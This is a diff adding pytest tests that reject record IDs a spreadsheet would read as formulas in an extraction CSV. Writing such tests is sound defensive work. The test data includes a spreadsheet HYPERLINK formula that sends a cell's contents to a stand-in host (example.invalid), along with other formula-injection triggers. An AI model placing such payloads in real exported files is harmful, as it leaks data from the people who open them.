@@ -3,6 +3,8 @@
 
 """The incident records and the sample (P5b, group 2). Made-up records only."""
 
+import csv
+import io
 import logging
 from pathlib import Path
 
@@ -10,6 +12,7 @@ import pytest
 from extraction_fixture import extraction_rules, record, write_corpus
 
 from landrelease_llm.extraction.corpus import Record, draw_sample, mine_stratum, read_corpus
+from landrelease_llm.extraction.outputs import COLUMNS, csv_row, write_extraction_csv
 from landrelease_llm.extraction.problems import RunRefused
 
 
@@ -36,6 +39,66 @@ def test_a_missing_id_refuses_the_file_with_a_count_and_no_text(tmp_path: Path) 
     with pytest.raises(RunRefused, match="id_missing: event_id: 2 record") as caught:
         read_corpus(write_corpus(tmp_path / "c.geojson", features), extraction_rules())
     assert "Secret" not in str(caught.value)
+
+
+UNSAFE_IDS = ['=HYPERLINK("https://example.invalid/?d="&B2,"x")', "+1", "@SUM(1)", "-1+1", "-", "-x", "-1.5", "\t=1"]
+
+
+@pytest.mark.parametrize("unsafe", UNSAFE_IDS)
+def test_an_id_a_spreadsheet_reads_as_a_formula_refuses_the_file_with_a_count_and_no_text(
+    tmp_path: Path, unsafe: str
+) -> None:
+    """M-28 (Phase 10d): the ID is the first column of `extraction.csv`, which is written unescaped."""
+    features = [record("e-1"), record(unsafe, "Secret made-up text.")]
+    with pytest.raises(RunRefused, match="id_unsafe: event_id: 1 record") as caught:
+        read_corpus(write_corpus(tmp_path / "c.geojson", features), extraction_rules())
+    assert unsafe.strip() not in str(caught.value) and "Secret" not in str(caught.value)
+
+
+def test_unsafe_ids_are_counted_together_with_missing_ones(tmp_path: Path) -> None:
+    features = [record("=1"), record("+2"), record(None), record("e-1")]
+    with pytest.raises(RunRefused) as caught:
+        read_corpus(write_corpus(tmp_path / "c.geojson", features), extraction_rules())
+    assert "id_missing: event_id: 1 record" in str(caught.value)
+    assert "id_unsafe: event_id: 2 record" in str(caught.value)
+
+
+ACCEPTED_IDS = ["-12", -7, 17, "e-1", "A@1", "x=1", "12-3"]
+
+
+def test_ordinary_ids_and_negative_whole_numbers_are_accepted(tmp_path: Path) -> None:
+    features = [record(value) for value in ACCEPTED_IDS]
+    records = read_corpus(write_corpus(tmp_path / "c.geojson", features), extraction_rules())
+    assert [r.event_id for r in records] == ["-12", "-7", "17", "e-1", "A@1", "x=1", "12-3"]
+
+
+def test_an_accepted_corpus_still_gives_a_byte_identical_extraction_csv(tmp_path: Path) -> None:
+    """M-28: the fix refuses at reading; `extraction.csv` stays the plain writer's output, the IDs as read."""
+    ids = ["-12", "17", "e-1", "A@1", "x=1"]
+    records = read_corpus(write_corpus(tmp_path / "c.geojson", [record(i) for i in ids]), extraction_rules())
+    lines = [
+        {
+            "event_id": r.event_id,
+            "run_id": "20261112T000000Z-0000000",
+            "status": "extracted",
+            "fields": {},
+            "place": {"status": "unresolved", "reason": None},
+            "event_class": None,
+            "event_class_confidence": None,
+        }
+        for r in records
+    ]
+    workbooks, source = {"tree": "0" * 64}, "made-up source"
+    path = tmp_path / "extraction.csv"
+    write_extraction_csv(path, lines, workbooks, source)
+    plain = io.StringIO(newline="")
+    writer = csv.DictWriter(plain, fieldnames=COLUMNS)
+    writer.writeheader()
+    for line in lines:
+        writer.writerow(csv_row(line, workbooks, source))
+    assert path.read_bytes() == plain.getvalue().encode("utf-8")
+    with path.open(encoding="utf-8", newline="") as handle:
+        assert [row["event_id"] for row in csv.DictReader(handle)] == ids
 
 
 def test_a_repeated_id_refuses_the_file(tmp_path: Path) -> None:
